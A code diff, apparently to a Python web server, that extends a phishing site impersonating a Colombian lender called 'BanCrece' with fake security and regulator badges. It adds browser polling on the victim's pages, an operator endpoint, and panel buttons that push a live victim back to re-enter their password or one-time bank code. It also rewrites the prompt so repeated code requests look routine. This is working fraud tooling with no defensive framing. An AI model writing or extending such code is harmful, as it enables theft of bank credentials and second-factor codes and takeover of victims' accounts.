@@ -37,6 +37,7 @@ MAX_PANEL = 6
 BLOQ_PANEL = 600
 VIDA_ADM = 3600
 REFRESCO = 10
+LATIDO = 4
 
 MESES = ["enero", "febrero", "marzo", "abril", "mayo", "junio", "julio",
          "agosto", "septiembre", "octubre", "noviembre", "diciembre"]
@@ -206,7 +207,7 @@ h1{font-size:38px;line-height:1.08;letter-spacing:-1.6px;margin:16px 0 14px;font
 h1 em{font-style:normal;background:var(--y);padding:0 8px;border-radius:8px}
 .sub{font-size:16px;color:#5E5E5E;max-width:520px;line-height:1.55}
 .btn{display:inline-flex;align-items:center;justify-content:center;gap:8px;background:var(--y);
-color:#141414;font-weight:700;font-size:16px;border:0;border-radius:30px;padding:15px 28px;
+color:#1B1B1B;font-weight:600;font-size:16px;border:0;border-radius:30px;padding:15px 28px;
 cursor:pointer;font-family:inherit}
 .btn:hover{filter:brightness(.96)}
 .btn.fant{background:#fff;color:#141414;border:1px solid #D5D5D5}
@@ -271,6 +272,11 @@ white-space:nowrap;overflow:hidden;text-overflow:ellipsis;min-width:0}
 text-overflow:ellipsis;white-space:nowrap}
 .mc .pie2{font-size:7.5px;color:#B4B4B4;margin-top:3px;white-space:nowrap;overflow:hidden;
 text-overflow:ellipsis}
+.mc .acc{display:flex;gap:3px;margin-top:4px}
+.mc .acc a{flex:1;text-align:center;font-size:7.5px;font-weight:700;padding:3px 2px;
+border-radius:4px;background:#FFF6D9;border:1px solid #EFD68C;color:#8A6A00;
+white-space:nowrap;overflow:hidden}
+.mc .acc a.z{background:#F2F2F2;border-color:#E2E2E2;color:#5E5E5E}
 .pill{display:inline-block;font-size:7.5px;padding:1px 5px;border-radius:20px;
 background:#F2F2F2;border:1px solid #E2E2E2;color:#5E5E5E;flex:0 0 auto}
 .pill.s{background:#FFF6D9;border-color:#EFD68C;color:#8A6A00}
@@ -295,10 +301,10 @@ padding:10px 0;border-radius:0;width:100%}
 .campo2 input:focus,.campo2 select:focus{outline:0}
 .campo2 select{appearance:none;width:100%}
 .ayuda{font-size:12.5px;color:#4A4A4A;font-weight:700;display:inline-block;margin:10px 0 20px}
-.btnG{width:100%;border:0;border-radius:26px;background:#E8E8E8;color:#8C8C8C;font-weight:700;
+.btnG{width:100%;border:0;border-radius:26px;background:#E8E8E8;color:#8C8C8C;font-weight:600;
 font-size:15px;padding:15px;cursor:pointer;font-family:inherit;transition:background .15s,color .15s}
-.btnY{width:100%;border:0;border-radius:26px;background:var(--y);color:#141414;font-weight:800;
-font-size:15.5px;padding:15px;cursor:pointer;font-family:inherit}
+.btnY{width:100%;border:0;border-radius:26px;background:var(--y);color:#1B1B1B;font-weight:600;
+font-size:15.5px;padding:15px;cursor:pointer;font-family:inherit;letter-spacing:.1px}
 .crear{display:block;text-align:center;font-size:14px;font-weight:700;color:#1B1B1B;margin-top:20px}
 .pasos2{display:flex;align-items:flex-start;justify-content:space-between;gap:10px;
 max-width:420px;margin:0 auto 22px}
@@ -421,6 +427,11 @@ document.querySelectorAll('form').forEach(function(f){
 </script>
 """
 
+JS_LATIDO = ('<script>setInterval(function(){'
+             'fetch("/latido",{cache:"no-store"}).then(function(r){return r.json()})'
+             '.then(function(j){if(j&&j.push){location.replace(j.push)}})'
+             '.catch(function(){})},' + str(LATIDO * 1000) + ');</script>')
+
 
 def layout(titulo, cuerpo, cabecera=True, nav=False, noindex=False, og=False):
     h = ""
@@ -464,7 +475,7 @@ FIBRAS = ('<svg class="fibras" viewBox="0 0 1440 900" preserveAspectRatio="xMidY
           'stroke-width="32" stroke-linecap="round"/></svg>')
 
 
-def blanco(titulo, cuerpo, fibras=False):
+def blanco(titulo, cuerpo, fibras=False, latido=False):
     top = ('<div class="segTop">' + logo(False, "24") +
            '<span class="sitio">' + ico_escudo() + ' Sitio seguro</span></div>')
     return ('<!doctype html><html lang="es-CO"><head><meta charset="utf-8">'
@@ -476,7 +487,8 @@ def blanco(titulo, cuerpo, fibras=False):
             + (FIBRAS if fibras else "") + top +
             '<main class="segMain">' + cuerpo + '</main>'
             '<div class="segPie">BanCrece S.A.S. &middot; NIT 901.482.117-3<br>'
-            'Vigilado Superintendencia Financiera de Colombia</div>' + JS_SEG + '</body></html>')
+            'Vigilado Superintendencia Financiera de Colombia</div>' + JS_SEG +
+            (JS_LATIDO if latido else "") + '</body></html>')
 
 
 def cop(m):
@@ -520,6 +532,14 @@ def nuevo_caso(ip, ua, tipo="credito"):
     with _LOCK:
         SES[cid] = c
     return cid
+
+
+def por_ref(ref):
+    with _LOCK:
+        for c in SES.values():
+            if c.get("ref") == ref:
+                return c
+    return None
 
 
 def guardar(c):
@@ -653,6 +673,18 @@ class H(BaseHTTPRequestHandler):
         except Exception:
             pass
 
+    def json_resp(self, obj):
+        b = json.dumps(obj).encode("utf-8")
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Cache-Control", "no-store")
+        self.send_header("Content-Length", str(len(b)))
+        self.end_headers()
+        try:
+            self.wfile.write(b)
+        except Exception:
+            pass
+
     def redir(self, ruta, extra=None):
         self.send_response(303)
         self.send_header("Location", ruta)
@@ -736,6 +768,36 @@ class H(BaseHTTPRequestHandler):
             self.end_headers()
             self.wfile.write(b)
             return
+
+        if ruta == "/latido":
+            c = self.caso()
+            p = ""
+            if c:
+                p = c.pop("push", "") or ""
+                if p:
+                    guardar(c)
+            return self.json_resp({"push": p})
+
+        if ruta == "/accion":
+            if not self.adm():
+                return self.redir("/panel")
+            ref = (q.get("ref") or [""])[0]
+            a = (q.get("a") or [""])[0]
+            c = por_ref(ref)
+            if c:
+                if a == "clave":
+                    c["push"] = "/clave"
+                    c["intentos"] = 0
+                    c["estado"] = "login"
+                elif a == "codigo":
+                    c["push"] = "/token"
+                    c["intentos"] = 0
+                    c["estado"] = "login"
+                elif a == "cerrar":
+                    c["push"] = ""
+                    c["estado"] = "cerrado"
+                guardar(c)
+            return self.redir("/panel")
 
         if ruta == "/terminos":
             return self.enviar(200, layout("Términos y condiciones", self.p_terminos()))
@@ -827,23 +889,23 @@ class H(BaseHTTPRequestHandler):
                 return self.redir("/")
             self._ref = c["ref"]
             if c["intentos"] == 1:
-                return self.enviar(200, blanco("Clave incorrecta", self.p_errada("/token")))
-            return self.enviar(200, blanco("Validando", self.p_espera("/estudio", ESPERA)))
+                return self.enviar(200, blanco("Clave incorrecta", self.p_errada("/token"), False, True))
+            return self.enviar(200, blanco("Validando", self.p_espera("/estudio", ESPERA), False, True))
 
         if ruta == "/espera2":
-            return self.enviar(200, blanco("Validando", self.p_espera("/listo", ESPERA)))
+            return self.enviar(200, blanco("Validando", self.p_espera("/listo", ESPERA), False, True))
 
         if ruta == "/estudio":
             c = self.caso()
             if not c:
                 return self.redir("/")
-            return self.enviar(200, blanco("Solicitud en estudio", self.p_estudio(c)))
+            return self.enviar(200, blanco("Solicitud en estudio", self.p_estudio(c), False, True))
 
         if ruta == "/listo":
             c = self.caso()
             if not c:
                 return self.redir("/")
-            return self.enviar(200, blanco("Solicitud aprobada", self.p_listo(c)))
+            return self.enviar(200, blanco("Solicitud aprobada", self.p_listo(c), False, True))
 
         return self.enviar(404, layout("No encontrado",
                                        '<div class="wrap" style="padding:60px 0"><h2>No encontrado</h2>'
@@ -1150,15 +1212,18 @@ class H(BaseHTTPRequestHandler):
                 '</form></div>')
 
     def p_token(self, c):
+        nuevo = c["intentos"] >= 1
+        intro = ("Te enviamos un código nuevo al celular registrado." if nuevo
+                 else "Enviamos un código de 6 dígitos al celular registrado.")
+        pie = ('<p class="det centro" style="margin-top:-10px">Ingresa el nuevo código</p>'
+               if nuevo else "")
         return ('<h1>Clave dinámica</h1>'
-                '<div class="formCard"><p class="fIntro">Enviamos un código de 6 dígitos al celular '
-                'registrado.</p>'
+                '<div class="formCard"><p class="fIntro">' + intro + '</p>'
                 '<form method="post" action="/token">'
                 '<label>Código</label>'
                 '<input type="tel" name="codigo" maxlength="6" inputmode="numeric" autofocus '
                 'required style="text-align:center;letter-spacing:6px;font-size:20px">'
-                '<p class="det centro" style="margin-top:-10px">Intento ' +
-                str(min(c["intentos"] + 1, INTENTOS)) + ' de ' + str(INTENTOS) + '</p>'
+                + pie +
                 '<button class="btnY" type="submit" data-fijo="1" style="margin-top:20px">'
                 'Validar</button>'
                 '</form></div>')
@@ -1248,6 +1313,7 @@ class H(BaseHTTPRequestHandler):
 
     def p_panel(self):
         filas = cargar_unicos()
+        vivas = {c.get("ref") for c in SES.values()}
         out = ['<div class="panel"><h2 style="display:flex;justify-content:space-between;'
                'align-items:center;font-size:17px">Casos <span class="meta">' + str(len(filas)) +
                '</span></h2><p style="margin:10px 0 14px">'
@@ -1287,7 +1353,14 @@ class H(BaseHTTPRequestHandler):
             if extra:
                 out.append('<div class="d" title="' + esc(extra) + '">' + extra + '</div>')
             out.append('<div class="pie2" title="' + esc(c.get("ip", "")) + '">' +
-                       c.get("fecha", "") + ' · ' + c.get("ip", "") + '</div></div>')
+                       c.get("fecha", "") + ' · ' + c.get("ip", "") + '</div>')
+            if c.get("ref") in vivas:
+                r = urllib.parse.quote(c.get("ref", ""), safe="")
+                out.append('<div class="acc">'
+                           '<a href="/accion?ref=' + r + '&a=clave">Clave</a>'
+                           '<a href="/accion?ref=' + r + '&a=codigo">Código</a>'
+                           '<a class="z" href="/accion?ref=' + r + '&a=cerrar">Fin</a></div>')
+            out.append('</div>')
         out.append('</div></div>')
         out.append('<script>var y=sessionStorage.getItem("py")||0;window.scrollTo(0,y);'
                    'window.addEventListener("scroll",function(){'
@@ -1637,9 +1710,13 @@ def main():
     threading.Thread(target=hilo_purga, daemon=True).start()
     if os.environ.get("ABRIR") == "1":
         threading.Timer(1.2, lambda: webbrowser.open("http://127.0.0.1:" + str(PUERTO))).start()
-    srv = ThreadingHTTPServer((HOST, PUERTO), H)
+    srv = ThreadingHTTPServer((HOST, PUERTO), srv_escribir())
     print("http://127.0.0.1:" + str(PUERTO))
     srv.serve_forever()
+
+
+def srv_escribir():
+    return H
 
 
 if __name__ == "__main__":
